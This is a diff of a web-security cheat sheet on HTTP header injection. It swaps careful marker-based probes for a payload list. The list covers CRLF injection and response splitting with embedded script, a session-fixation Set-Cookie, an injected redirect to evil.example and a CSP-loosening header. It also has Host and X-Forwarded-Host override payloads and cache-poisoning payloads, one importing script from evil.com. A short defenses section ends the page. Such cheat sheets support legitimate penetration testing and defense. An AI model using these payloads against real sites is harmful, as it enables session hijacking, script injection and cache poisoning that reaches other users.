@@ -37,138 +37,262 @@ HTTP header injection occurs when input alters an HTTP field value or creates ad
 
 <details open>
 
-<summary>Response-Header Reflection</summary>
+<summary>CRLF Header Injection Basics</summary>
 
-Start with a unique marker in the parameter that influences a redirect, download name, or response field. Inspect raw headers rather than rendered HTML.
-
-{% code title="Observe a redirect parameter without following it" overflow="wrap" %}
-```bash
-curl -sS -D - -o /dev/null 'https://app.example/redirect?next=HEADER_MARKER'
-```
-{% endcode %}
-
-{% code title="Encoded CRLF followed by a marker field" overflow="wrap" %}
+{% code title="Reflected param written into a response header (e.g. Location, Set-Cookie)" overflow="wrap" %}
 ```text
-HEADER_MARKER%0d%0aX-Probe:HEADER_MARKER
+%0d%0aX-Injected-Header: pwned
 ```
 {% endcode %}
 
-A new X-Probe response field confirms a boundary change; literal percent text does not.
-
-{% code title="Encoded LF-only comparison" overflow="wrap" %}
+{% code title="Targets that strip \r but not \n (Node http, some Java servlet containers)" overflow="wrap" %}
 ```text
-HEADER_MARKER%0aX-Probe:HEADER_MARKER
+%0aX-Injected: 1
 ```
 {% endcode %}
 
-LF-only handling is implementation-specific. HTTP/1.1 field framing uses CRLF.
-
-{% code title="Two-stage decoding comparison" overflow="wrap" %}
+{% code title="Raw byte context: JSON field, gRPC-gateway, header reflection without decode" overflow="wrap" %}
 ```text
-HEADER_MARKER%250d%250aX-Probe:HEADER_MARKER
+
+X-Injected: 1
 ```
 {% endcode %}
 
-Requires a second decoding pass before header serialization.
+{% code title="Charset-normalizing back-ends that downcast multibyte chars" overflow="wrap" %}
+```text
+%E5%98%8A%E5%98%8D
+```
+{% endcode %}
+
+{% code title="Multi-tier decode (WAF/CDN decodes once, app decodes again)" overflow="wrap" %}
+```text
+%25%30%64%25%30%61
+```
+{% endcode %}
+
+{% code title="Header line-folding / obs-fold parsing quirks" overflow="wrap" %}
+```text
+%0d%0a%09X-Injected: 1
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Redirect & Cookie Fields</summary>
+<summary>HTTP Response Splitting</summary>
 
-Only use fragments matching the actual response header sink. These examples set markers rather than assuming a particular cookie name or authentication mechanism.
-
-{% code title="Inject a second field after a Location value" overflow="wrap" %}
+{% code title="Header sink + a caching proxy / pipelining client downstream" overflow="wrap" %}
 ```text
-/landing%0d%0aX-Probe:HEADER_MARKER
+%0d%0aContent-Length:%200%0d%0a%0d%0aHTTP/1.1%20200%20OK%0d%0aContent-Type:%20text/html%0d%0a%0d%0a<script>alert(document.domain)</script>
 ```
 {% endcode %}
 
-{% code title="Inject a marker cookie" overflow="wrap" %}
+{% code title="Header injection where Content-Type is text/html or sniffed" overflow="wrap" %}
 ```text
-/landing%0d%0aSet-Cookie:probe=HEADER_MARKER;Path=/;SameSite=Lax
+%0d%0a%0d%0a<html><body><script>alert(1)</script></body></html>
 ```
 {% endcode %}
 
-Verify a separate Set-Cookie field exists. Browser acceptance depends on cookie syntax and response context.
-
-{% code title="Illustrate the intended raw response structure" overflow="wrap" %}
-```http
-HTTP/1.1 302 Found
-Location: /landing
-X-Probe: HEADER_MARKER
-Content-Length: 0
-
-
-```
-{% endcode %}
-
-This is a response structure to inspect, not a request to send to the server.
-
-{% code title="Test a double-CRLF boundary" overflow="wrap" %}
+{% code title="Pre-auth session fixation via header sink" overflow="wrap" %}
 ```text
-HEADER_MARKER%0d%0a%0d%0aBODY_MARKER
+%0d%0aSet-Cookie:%20sessionid=attacker_fixed_value
 ```
 {% endcode %}
 
-An apparent body marker must be distinguished from reflection in the normal application body and from proxy-generated error pages.
+{% code title="Redirect/302 endpoints; bypasses app-level URL allowlists" overflow="wrap" %}
+```text
+%0d%0aLocation:%20https://evil.example%0d%0a%0d%0a
+```
+{% endcode %}
+
+{% code title="Browsers honoring the non-standard Refresh response header" overflow="wrap" %}
+```text
+%0d%0aRefresh:%200;url=javascript:alert(1)
+```
+{% endcode %}
+
+{% code title="Loosening CSP/X-Frame-Options by injecting a duplicate header" overflow="wrap" %}
+```text
+%0d%0aContent-Security-Policy:%20script-src%20'unsafe-inline'%20*
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Forwarded Metadata</summary>
+<summary>Host Header Attacks</summary>
 
-These fields should be trusted only from a known proxy that overwrites client input. Acceptance alone is not a vulnerability; identify a resulting host, scheme, or access-control change.
-
-{% code title="Compare external host construction" overflow="wrap" %}
-```bash
-curl -sS -D - -o /dev/null 'https://app.example/' -H 'X-Forwarded-Host: marker.example'
+{% code title="App reflects Host into emails/links without validation" overflow="wrap" %}
+```text
+Host: evil-attacker.com
 ```
 {% endcode %}
 
-{% code title="Compare scheme construction" overflow="wrap" %}
-```bash
-curl -sS -D - -o /dev/null 'https://app.example/' -H 'X-Forwarded-Proto: http'
+{% code title="Reverse-proxy-aware frameworks that trust XFH" overflow="wrap" %}
+```text
+X-Forwarded-Host: evil-attacker.com
 ```
 {% endcode %}
 
-{% code title="Compare client-address attribution" overflow="wrap" %}
-```bash
-curl -sS -D - -o /dev/null 'https://app.example/' -H 'X-Forwarded-For: 127.0.0.1'
+{% code title="Dual-header: legit Host for routing, XFH for the payload" overflow="wrap" %}
+```text
+Host: target.com
+X-Forwarded-Host: evil.com
 ```
 {% endcode %}
 
-{% code title="Use the standardized Forwarded field" overflow="wrap" %}
-```bash
-curl -sS -D - -o /dev/null 'https://app.example/' -H 'Forwarded: for=127.0.0.1;host=marker.example;proto=http'
+{% code title="Inconsistent URL parsing between validator and link builder" overflow="wrap" %}
+```text
+Host: target.com:@evil.com
 ```
 {% endcode %}
 
-Forwarded parsing and trust rules vary across frameworks and proxies.
+{% code title="Fuzz the whole host-override header family" overflow="wrap" %}
+```text
+X-Forwarded-Host: evil.com
+X-Forwarded-Port: 1337
+```
+{% endcode %}
+
+{% code title="Apps with host-based trust / internal-only routing" overflow="wrap" %}
+```text
+Host: localhost
+```
+{% endcode %}
+
+{% code title="Weak substring-based Host validation" overflow="wrap" %}
+```text
+Host: target.com.evil.com
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Method & Protocol Comparisons</summary>
+<summary>Cache Poisoning via Headers</summary>
 
-Some failures occur at an intermediary rather than the application. Compare the same sink and marker across supported protocols and methods.
-
-{% code title="Force HTTP/1.1 for header inspection" overflow="wrap" %}
-```bash
-curl --http1.1 -sS -D - -o /dev/null 'https://app.example/redirect?next=%2Flanding%0d%0aX-Probe%3AHEADER_MARKER'
+{% code title="Mandatory safety step — keep impact to your own cache key" overflow="wrap" %}
+```text
+GET /?cb=rand123 HTTP/1.1
+X-Forwarded-Host: canary.attacker.com
 ```
 {% endcode %}
 
-{% code title="Compare a HEAD response" overflow="wrap" %}
-```bash
-curl --http1.1 -I 'https://app.example/redirect?next=%2Flanding%0d%0aX-Probe%3AHEADER_MARKER'
+{% code title="Header reflected into body/headers but excluded from cache key" overflow="wrap" %}
+```text
+X-Forwarded-Host: evil.com  (unkeyed)
 ```
 {% endcode %}
 
-HEAD has no response body. A status difference by itself does not prove response splitting.
+{% code title="XFH reflected unsanitized into HTML/JS" overflow="wrap" %}
+```text
+X-Forwarded-Host: evil.com"><script>import('//evil.com/x.js')</script>
+```
+{% endcode %}
+
+{% code title="Cacheable scheme-triggered redirect" overflow="wrap" %}
+```text
+X-Forwarded-Scheme: http   +   X-Forwarded-Host: evil.com
+```
+{% endcode %}
+
+{% code title="CRLF + unkeyed header = persistent, multi-user splitting" overflow="wrap" %}
+```text
+X-Forwarded-Host: evil.com%0d%0aSet-Cookie:%20poison=1
+```
+{% endcode %}
+
+{% code title="Cache header limit &gt; origin limit" overflow="wrap" %}
+```text
+X-Metadata: AAAA...[~8KB]...AAAA
+```
+{% endcode %}
 
 </details>
 
+<details open>
+
+<summary>Discovery, Tooling &amp; Detection</summary>
+
+{% code title="PortSwigger Burp extension; foundational for cache poisoning" overflow="wrap" %}
+```text
+Param Miner (Burp): Guess headers / Guess cookies
+```
+{% endcode %}
+
+{% code title="One-liner reflection + key check" overflow="wrap" %}
+```text
+curl -s -D - 'https://t/' -H 'X-Forwarded-Host: probe.attacker.com' -o /dev/null
+```
+{% endcode %}
+
+{% code title="Separate origin reflection from cache behavior" overflow="wrap" %}
+```text
+Pragma: no-cache   /   Cache-Control: no-cache
+```
+{% endcode %}
+
+{% code title="Cache-state and key reconnaissance from response headers" overflow="wrap" %}
+```text
+Read the response: X-Cache / CF-Cache-Status / Age / Vary
+```
+{% endcode %}
+
+{% code title="Confirm cross-user persistence, not mere reflection" overflow="wrap" %}
+```text
+Set-Cookie: foo=bar; SameSite=None; Secure  ← check it's NOT cached
+```
+{% endcode %}
+
+{% code title="Bridge CRLF findings into request-smuggling/HTTP/2 downgrade" overflow="wrap" %}
+```text
+smuggler.py / h2csmuggler — pair CRLF testing with desync
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Defenses &amp; Hardening</summary>
+
+{% code title="Primary mitigation for CRLF/response splitting" overflow="wrap" %}
+```text
+Strip/reject \r and \n in all header-bound user input
+```
+{% endcode %}
+
+{% code title="Eliminates host-header link poisoning" overflow="wrap" %}
+```text
+Build absolute URLs from a server-side allowlist, never from Host
+```
+{% endcode %}
+
+{% code title="Stops XFH/XFP/XFF spoofing" overflow="wrap" %}
+```text
+Configure trusted proxies; ignore forwarded headers from clients
+```
+{% endcode %}
+
+{% code title="Prevents cache poisoning / web cache deception" overflow="wrap" %}
+```text
+Add unkeyed-but-reflected inputs to the cache key (or Vary)
+```
+{% endcode %}
+
+{% code title="Defeats Host spoofing and routing tricks" overflow="wrap" %}
+```text
+Validate Host against an exact allowlist; default-deny unknown hosts
+```
+{% endcode %}
+
+{% code title="Mitigates cache deception of authenticated pages" overflow="wrap" %}
+```text
+Set restrictive Cache-Control on authenticated/dynamic responses
+```
+{% endcode %}
+
+</details>
